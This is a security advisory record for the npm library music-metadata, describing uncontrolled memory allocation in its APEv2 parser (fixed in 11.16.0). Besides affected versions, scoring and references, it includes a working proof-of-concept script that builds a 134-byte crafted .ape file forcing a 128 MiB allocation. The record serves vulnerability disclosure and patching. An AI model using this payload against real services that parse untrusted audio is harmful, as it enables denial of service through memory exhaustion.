@@ -1,0 +1,498 @@
+advisory_id: GHSA-53v6-4h7p-p4gj
+datasource_id: github_osv/GHSA-53v6-4h7p-p4gj
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-53v6-4h7p-p4gj/GHSA-53v6-4h7p-p4gj.json
+aliases:
+  - CVE-2026-107387
+summary: |
+  music-metadata: Uncontrolled memory allocation in APEv2 parser
+  ## Summary
+
+  `music-metadata` 11.15.0 is vulnerable to uncontrolled memory allocation in the APEv2 parser.
+
+  The parser reads the size of an APEv2 tag item from the input file and uses that value to allocate memory before checking whether the file actually contains that many bytes. A small crafted `.ape` file can declare a very large binary tag item, such as cover art, and force the parser to allocate a large buffer.
+
+  This issue is specific to APEv2 parsing and is separate from the ID3v2, MP4, and EBML advisories.
+
+  ## Affected component
+
+  - `lib/apev2/APEv2Token.ts`
+  - `lib/apev2/APEv2Parser.ts`
+
+  The untrusted size is read here:
+
+  ```ts
+  size: Token.UINT32_LE.get(buf, off)
+  ```
+
+  It is later used directly for allocation when parsing binary tag items:
+
+  ```ts
+  const picData = new Uint8Array(tagItemHeader.size);
+  await this.tokenizer.readBuffer(picData);
+  ```
+
+  The allocation happens before the parser confirms that the declared size fits inside the remaining file data.
+
+  ## Impact
+
+  An application that parses untrusted `.ape` files with `music-metadata` may be vulnerable to denial of service through memory exhaustion.
+
+  The demonstrated payload is only 134 bytes but causes a 128 MiB allocation with default options. Concurrent or repeated parses can multiply the memory impact.
+
+  The impact is limited to availability. No confidentiality or integrity impact has been demonstrated.
+
+  ## Proof of Concept
+
+  Run from the project checkout after compiling the source:
+
+  ```bash
+  npm install --ignore-scripts
+  npm run compile-src:dev
+  node --expose-gc poc-apev2-memory.mjs
+  ```
+
+  `poc-apev2-memory.mjs`:
+
+  ```js
+  import { parseBuffer } from './lib/core.js';
+
+  const le16 = n => Uint8Array.from([n & 255, n >>> 8]);
+  const le32 = n => Uint8Array.from([n & 255, n >>> 8 & 255, n >>> 16 & 255, n >>> 24]);
+  const cat = (...parts) => {
+    const out = new Uint8Array(parts.reduce((n, p) => n + p.length, 0));
+    let off = 0;
+    for (const p of parts) out.set(p, off), off += p.length;
+    return out;
+  };
+
+  const big = 0x08000000; // 128 MiB
+
+  const desc = cat(
+    Buffer.from('MAC '), le32(4000), le32(52), le32(24),
+    le32(0), le32(0), le32(0), le32(0), le32(0), new Uint8Array(16)
+  );
+
+  const hdr = cat(
+    le16(0), le16(0), le32(1), le32(1), le32(1),
+    le16(16), le16(1), le32(44100)
+  );
+
+  const key = Buffer.from('Cover Art (Front)\0', 'ascii');
+  const item = cat(le32(big), le32(2));
+
+  const tag = cat(
+    Buffer.from('APETAGEX'),
+    le32(2000),
+    le32(32 + item.length + key.length + big),
+    le32(1),
+    le32(0),
+    new Uint8Array(8)
+  );
+
+  const payload = cat(desc, hdr, tag, item, key);
+
+  if (global.gc) global.gc();
+  const before = process.memoryUsage();
+
+  try {
+    await parseBuffer(payload, { mimeType: 'audio/ape' });
+  } catch (error) {
+    console.log(error.constructor.name + ': ' + error.message);
+  }
+
+  const after = process.memoryUsage();
+  console.log('input bytes:', payload.byteLength);
+  console.log('arrayBuffers delta MB:', ((after.arrayBuffers - before.arrayBuffers) / 1024 / 1024).toFixed(2));
+  ```
+
+  ## Observed result
+
+  On `music-metadata` 11.15.0:
+
+  ```text
+  EndOfStreamError: End-Of-Stream
+  input bytes: 134
+  arrayBuffers delta MB: 128.00
+  ```
+
+  The parser throws after reaching end-of-stream, but the large allocation has already happened.
+
+  ## Expected result
+
+  The parser should reject the malformed APEv2 tag before allocating memory for the declared item size.
+
+  ## Suggested fix
+
+  Validate `tagItemHeader.size` before allocation. The parser should reject tag item sizes that exceed the remaining tag/file data or a reasonable maximum size. Binary items should not allocate `tagItemHeader.size` until the size has been checked.
+impacted_packages:
+  - purl: pkg:npm/music-metadata
+    affected_versions: vers:npm/<11.16.0
+    fixed_versions: vers:npm/11.16.0
+    affected_packages:
+      - pkg:npm/music-metadata@0.0.1
+      - pkg:npm/music-metadata@0.0.2
+      - pkg:npm/music-metadata@0.1.0
+      - pkg:npm/music-metadata@0.1.1
+      - pkg:npm/music-metadata@0.1.2
+      - pkg:npm/music-metadata@0.6.0
+      - pkg:npm/music-metadata@0.6.1
+      - pkg:npm/music-metadata@0.6.2
+      - pkg:npm/music-metadata@0.6.3
+      - pkg:npm/music-metadata@0.6.5
+      - pkg:npm/music-metadata@0.7.0
+      - pkg:npm/music-metadata@0.7.1
+      - pkg:npm/music-metadata@0.7.2
+      - pkg:npm/music-metadata@0.7.3
+      - pkg:npm/music-metadata@0.7.4
+      - pkg:npm/music-metadata@0.7.5
+      - pkg:npm/music-metadata@0.7.6
+      - pkg:npm/music-metadata@0.7.7
+      - pkg:npm/music-metadata@0.7.8
+      - pkg:npm/music-metadata@0.7.9
+      - pkg:npm/music-metadata@0.7.10
+      - pkg:npm/music-metadata@0.7.11
+      - pkg:npm/music-metadata@0.7.12
+      - pkg:npm/music-metadata@0.7.13
+      - pkg:npm/music-metadata@0.7.14
+      - pkg:npm/music-metadata@0.7.16
+      - pkg:npm/music-metadata@0.7.17
+      - pkg:npm/music-metadata@0.8.0
+      - pkg:npm/music-metadata@0.8.1
+      - pkg:npm/music-metadata@0.8.2
+      - pkg:npm/music-metadata@0.8.3
+      - pkg:npm/music-metadata@0.8.4
+      - pkg:npm/music-metadata@0.8.5
+      - pkg:npm/music-metadata@0.8.6
+      - pkg:npm/music-metadata@0.8.7
+      - pkg:npm/music-metadata@0.8.8
+      - pkg:npm/music-metadata@0.9.0
+      - pkg:npm/music-metadata@0.9.1
+      - pkg:npm/music-metadata@0.9.2
+      - pkg:npm/music-metadata@0.9.3
+      - pkg:npm/music-metadata@0.9.4
+      - pkg:npm/music-metadata@0.9.5
+      - pkg:npm/music-metadata@0.9.6
+      - pkg:npm/music-metadata@0.9.7
+      - pkg:npm/music-metadata@0.9.8
+      - pkg:npm/music-metadata@0.9.10
+      - pkg:npm/music-metadata@0.9.11
+      - pkg:npm/music-metadata@0.9.12
+      - pkg:npm/music-metadata@0.9.13
+      - pkg:npm/music-metadata@0.9.14
+      - pkg:npm/music-metadata@0.9.15
+      - pkg:npm/music-metadata@0.10.1
+      - pkg:npm/music-metadata@0.10.2
+      - pkg:npm/music-metadata@0.10.3
+      - pkg:npm/music-metadata@0.11.0
+      - pkg:npm/music-metadata@0.11.1
+      - pkg:npm/music-metadata@0.11.2
+      - pkg:npm/music-metadata@0.11.3
+      - pkg:npm/music-metadata@0.11.4
+      - pkg:npm/music-metadata@0.11.5
+      - pkg:npm/music-metadata@1.0.0
+      - pkg:npm/music-metadata@1.1.0
+      - pkg:npm/music-metadata@2.0.0
+      - pkg:npm/music-metadata@2.0.1
+      - pkg:npm/music-metadata@2.0.2
+      - pkg:npm/music-metadata@2.0.3
+      - pkg:npm/music-metadata@2.0.4
+      - pkg:npm/music-metadata@2.1.0
+      - pkg:npm/music-metadata@2.2.0
+      - pkg:npm/music-metadata@2.3.0
+      - pkg:npm/music-metadata@2.3.1
+      - pkg:npm/music-metadata@2.3.2
+      - pkg:npm/music-metadata@2.3.3
+      - pkg:npm/music-metadata@2.4.0
+      - pkg:npm/music-metadata@2.4.1
+      - pkg:npm/music-metadata@2.4.2
+      - pkg:npm/music-metadata@2.4.3
+      - pkg:npm/music-metadata@2.6.0
+      - pkg:npm/music-metadata@2.6.1
+      - pkg:npm/music-metadata@2.6.2
+      - pkg:npm/music-metadata@2.7.1
+      - pkg:npm/music-metadata@2.8.0
+      - pkg:npm/music-metadata@2.8.1
+      - pkg:npm/music-metadata@3.0.0
+      - pkg:npm/music-metadata@3.1.0
+      - pkg:npm/music-metadata@3.1.1
+      - pkg:npm/music-metadata@3.1.2
+      - pkg:npm/music-metadata@3.1.3
+      - pkg:npm/music-metadata@3.1.4
+      - pkg:npm/music-metadata@3.1.5
+      - pkg:npm/music-metadata@3.1.6
+      - pkg:npm/music-metadata@3.2.0
+      - pkg:npm/music-metadata@3.2.1
+      - pkg:npm/music-metadata@3.2.2
+      - pkg:npm/music-metadata@3.2.3
+      - pkg:npm/music-metadata@3.2.4
+      - pkg:npm/music-metadata@3.3.0
+      - pkg:npm/music-metadata@3.3.1
+      - pkg:npm/music-metadata@3.3.2
+      - pkg:npm/music-metadata@3.4.0
+      - pkg:npm/music-metadata@3.4.1
+      - pkg:npm/music-metadata@3.5.0
+      - pkg:npm/music-metadata@3.5.1
+      - pkg:npm/music-metadata@3.5.2
+      - pkg:npm/music-metadata@3.5.3
+      - pkg:npm/music-metadata@3.5.4
+      - pkg:npm/music-metadata@3.6.0-beta.0
+      - pkg:npm/music-metadata@3.6.0-beta.1
+      - pkg:npm/music-metadata@3.6.0-beta.3
+      - pkg:npm/music-metadata@3.6.0-beta.4
+      - pkg:npm/music-metadata@3.6.0
+      - pkg:npm/music-metadata@3.6.1
+      - pkg:npm/music-metadata@3.7.0
+      - pkg:npm/music-metadata@3.8.0
+      - pkg:npm/music-metadata@4.0.0
+      - pkg:npm/music-metadata@4.0.1
+      - pkg:npm/music-metadata@4.1.0
+      - pkg:npm/music-metadata@4.1.1
+      - pkg:npm/music-metadata@4.1.2
+      - pkg:npm/music-metadata@4.2.0
+      - pkg:npm/music-metadata@4.2.1
+      - pkg:npm/music-metadata@4.2.2
+      - pkg:npm/music-metadata@4.2.3
+      - pkg:npm/music-metadata@4.2.4
+      - pkg:npm/music-metadata@4.3.0
+      - pkg:npm/music-metadata@4.3.1
+      - pkg:npm/music-metadata@4.4.0
+      - pkg:npm/music-metadata@4.5.0
+      - pkg:npm/music-metadata@4.5.2
+      - pkg:npm/music-metadata@4.5.3
+      - pkg:npm/music-metadata@4.6.0
+      - pkg:npm/music-metadata@4.7.0
+      - pkg:npm/music-metadata@4.8.0
+      - pkg:npm/music-metadata@4.8.1
+      - pkg:npm/music-metadata@4.8.2
+      - pkg:npm/music-metadata@4.8.3
+      - pkg:npm/music-metadata@4.8.4
+      - pkg:npm/music-metadata@4.9.0
+      - pkg:npm/music-metadata@4.9.1
+      - pkg:npm/music-metadata@4.9.2
+      - pkg:npm/music-metadata@5.0.0
+      - pkg:npm/music-metadata@5.0.1
+      - pkg:npm/music-metadata@5.0.2
+      - pkg:npm/music-metadata@5.1.0
+      - pkg:npm/music-metadata@5.1.1
+      - pkg:npm/music-metadata@5.2.0
+      - pkg:npm/music-metadata@5.3.0
+      - pkg:npm/music-metadata@5.3.1
+      - pkg:npm/music-metadata@5.3.2
+      - pkg:npm/music-metadata@5.4.0
+      - pkg:npm/music-metadata@5.4.1
+      - pkg:npm/music-metadata@5.4.2
+      - pkg:npm/music-metadata@5.4.3
+      - pkg:npm/music-metadata@6.0.0
+      - pkg:npm/music-metadata@6.0.1
+      - pkg:npm/music-metadata@6.1.0
+      - pkg:npm/music-metadata@6.1.1
+      - pkg:npm/music-metadata@6.1.2
+      - pkg:npm/music-metadata@6.2.0
+      - pkg:npm/music-metadata@6.3.0
+      - pkg:npm/music-metadata@6.3.1
+      - pkg:npm/music-metadata@6.3.2
+      - pkg:npm/music-metadata@6.3.3
+      - pkg:npm/music-metadata@6.3.4
+      - pkg:npm/music-metadata@6.3.5
+      - pkg:npm/music-metadata@6.3.6
+      - pkg:npm/music-metadata@6.3.7
+      - pkg:npm/music-metadata@6.4.0
+      - pkg:npm/music-metadata@7.0.0
+      - pkg:npm/music-metadata@7.0.1
+      - pkg:npm/music-metadata@7.0.2
+      - pkg:npm/music-metadata@7.1.0
+      - pkg:npm/music-metadata@7.1.1
+      - pkg:npm/music-metadata@7.1.2
+      - pkg:npm/music-metadata@7.2.0
+      - pkg:npm/music-metadata@7.3.0
+      - pkg:npm/music-metadata@7.4.0
+      - pkg:npm/music-metadata@7.4.1
+      - pkg:npm/music-metadata@7.5.0
+      - pkg:npm/music-metadata@7.5.1
+      - pkg:npm/music-metadata@7.5.2
+      - pkg:npm/music-metadata@7.5.3
+      - pkg:npm/music-metadata@7.6.0
+      - pkg:npm/music-metadata@7.6.1
+      - pkg:npm/music-metadata@7.6.2
+      - pkg:npm/music-metadata@7.6.3
+      - pkg:npm/music-metadata@7.6.4
+      - pkg:npm/music-metadata@7.6.5
+      - pkg:npm/music-metadata@7.6.6
+      - pkg:npm/music-metadata@7.6.7
+      - pkg:npm/music-metadata@7.6.8
+      - pkg:npm/music-metadata@7.7.0
+      - pkg:npm/music-metadata@7.8.0
+      - pkg:npm/music-metadata@7.8.1
+      - pkg:npm/music-metadata@7.8.2
+      - pkg:npm/music-metadata@7.8.3
+      - pkg:npm/music-metadata@7.8.4
+      - pkg:npm/music-metadata@7.8.5
+      - pkg:npm/music-metadata@7.8.6
+      - pkg:npm/music-metadata@7.8.7
+      - pkg:npm/music-metadata@7.8.8
+      - pkg:npm/music-metadata@7.9.0
+      - pkg:npm/music-metadata@7.9.1
+      - pkg:npm/music-metadata@7.10.0
+      - pkg:npm/music-metadata@7.11.0
+      - pkg:npm/music-metadata@7.11.1
+      - pkg:npm/music-metadata@7.11.2
+      - pkg:npm/music-metadata@7.11.3
+      - pkg:npm/music-metadata@7.11.4
+      - pkg:npm/music-metadata@7.11.5
+      - pkg:npm/music-metadata@7.11.6
+      - pkg:npm/music-metadata@7.11.7
+      - pkg:npm/music-metadata@7.11.8
+      - pkg:npm/music-metadata@7.11.9
+      - pkg:npm/music-metadata@7.12.0
+      - pkg:npm/music-metadata@7.12.1
+      - pkg:npm/music-metadata@7.12.2
+      - pkg:npm/music-metadata@7.12.3
+      - pkg:npm/music-metadata@7.12.4
+      - pkg:npm/music-metadata@7.12.5
+      - pkg:npm/music-metadata@7.12.6
+      - pkg:npm/music-metadata@7.13.0
+      - pkg:npm/music-metadata@7.13.1
+      - pkg:npm/music-metadata@7.13.2
+      - pkg:npm/music-metadata@7.13.3
+      - pkg:npm/music-metadata@7.13.4
+      - pkg:npm/music-metadata@7.13.5
+      - pkg:npm/music-metadata@7.14.0
+      - pkg:npm/music-metadata@8.0.0
+      - pkg:npm/music-metadata@8.0.1
+      - pkg:npm/music-metadata@8.1.0
+      - pkg:npm/music-metadata@8.1.1
+      - pkg:npm/music-metadata@8.1.2
+      - pkg:npm/music-metadata@8.1.3
+      - pkg:npm/music-metadata@8.1.4
+      - pkg:npm/music-metadata@8.1.5
+      - pkg:npm/music-metadata@8.2.0
+      - pkg:npm/music-metadata@8.3.0
+      - pkg:npm/music-metadata@9.0.0
+      - pkg:npm/music-metadata@9.0.1
+      - pkg:npm/music-metadata@9.0.2
+      - pkg:npm/music-metadata@9.0.3
+      - pkg:npm/music-metadata@10.0.0
+      - pkg:npm/music-metadata@10.0.1
+      - pkg:npm/music-metadata@10.1.0
+      - pkg:npm/music-metadata@10.2.0
+      - pkg:npm/music-metadata@10.3.0
+      - pkg:npm/music-metadata@10.3.1
+      - pkg:npm/music-metadata@10.4.0
+      - pkg:npm/music-metadata@10.5.0
+      - pkg:npm/music-metadata@10.5.1
+      - pkg:npm/music-metadata@10.6.0
+      - pkg:npm/music-metadata@10.6.1
+      - pkg:npm/music-metadata@10.6.2
+      - pkg:npm/music-metadata@10.6.3
+      - pkg:npm/music-metadata@10.6.4
+      - pkg:npm/music-metadata@10.6.5
+      - pkg:npm/music-metadata@10.7.0
+      - pkg:npm/music-metadata@10.7.1
+      - pkg:npm/music-metadata@10.8.0-beta.0
+      - pkg:npm/music-metadata@10.8.0-beta.1
+      - pkg:npm/music-metadata@10.8.0-beta.2
+      - pkg:npm/music-metadata@10.8.0-beta.3
+      - pkg:npm/music-metadata@10.8.0
+      - pkg:npm/music-metadata@10.8.1
+      - pkg:npm/music-metadata@10.8.2
+      - pkg:npm/music-metadata@10.8.3
+      - pkg:npm/music-metadata@10.9.0
+      - pkg:npm/music-metadata@10.9.1
+      - pkg:npm/music-metadata@11.0.0
+      - pkg:npm/music-metadata@11.0.1
+      - pkg:npm/music-metadata@11.0.2
+      - pkg:npm/music-metadata@11.0.3
+      - pkg:npm/music-metadata@11.0.4
+      - pkg:npm/music-metadata@11.0.5
+      - pkg:npm/music-metadata@11.1.0
+      - pkg:npm/music-metadata@11.1.1
+      - pkg:npm/music-metadata@11.2.0
+      - pkg:npm/music-metadata@11.2.1
+      - pkg:npm/music-metadata@11.2.2
+      - pkg:npm/music-metadata@11.2.3
+      - pkg:npm/music-metadata@11.3.0
+      - pkg:npm/music-metadata@11.4.0
+      - pkg:npm/music-metadata@11.5.0
+      - pkg:npm/music-metadata@11.6.0
+      - pkg:npm/music-metadata@11.6.1
+      - pkg:npm/music-metadata@11.7.0
+      - pkg:npm/music-metadata@11.7.1
+      - pkg:npm/music-metadata@11.7.2
+      - pkg:npm/music-metadata@11.7.3
+      - pkg:npm/music-metadata@11.8.0
+      - pkg:npm/music-metadata@11.8.1
+      - pkg:npm/music-metadata@11.8.2
+      - pkg:npm/music-metadata@11.8.3
+      - pkg:npm/music-metadata@11.9.0
+      - pkg:npm/music-metadata@11.10.0
+      - pkg:npm/music-metadata@11.10.1
+      - pkg:npm/music-metadata@11.10.2
+      - pkg:npm/music-metadata@11.10.3
+      - pkg:npm/music-metadata@11.10.4
+      - pkg:npm/music-metadata@11.10.5
+      - pkg:npm/music-metadata@11.10.6
+      - pkg:npm/music-metadata@11.11.0
+      - pkg:npm/music-metadata@11.11.1
+      - pkg:npm/music-metadata@11.11.2
+      - pkg:npm/music-metadata@11.12.0
+      - pkg:npm/music-metadata@11.12.1
+      - pkg:npm/music-metadata@11.12.2
+      - pkg:npm/music-metadata@11.12.3
+      - pkg:npm/music-metadata@11.13.0
+      - pkg:npm/music-metadata@11.14.0
+      - pkg:npm/music-metadata@11.15.0
+    fixed_packages:
+      - pkg:npm/music-metadata@11.16.0
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/borewit/music-metadata
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/borewit/music-metadata
+        commit: b3bf52cb6021b046f33ba47583e19ab8f10dd235
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '6.2'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:L/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-53v6-4h7p-p4gj/GHSA-53v6-4h7p-p4gj.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-789
+references:
+  - url: https://github.com/Borewit/music-metadata
+    reference_type:
+    reference_id:
+  - url: https://github.com/Borewit/music-metadata/pull/2744
+    reference_type: other
+    reference_id: 2744
+  - url: https://github.com/Borewit/music-metadata/commit/b3bf52cb6021b046f33ba47583e19ab8f10dd235
+    reference_type: other
+    reference_id: b3bf52cb6021b046f33ba47583e19ab8f10dd235
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-107387
+    reference_type:
+    reference_id: CVE-2026-107387
+  - url: https://github.com/Borewit/music-metadata/security/advisories/GHSA-53v6-4h7p-p4gj
+    reference_type: other
+    reference_id: GHSA-53v6-4h7p-p4gj
+  - url: https://github.com/Borewit/music-metadata/releases/tag/v11.16.0
+    reference_type: other
+    reference_id: v11.16.0
+exploits: []
+status: Published
+date_published: '2026-10-08 19:43:22+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '5.6'
+  risk_score: '2.8'
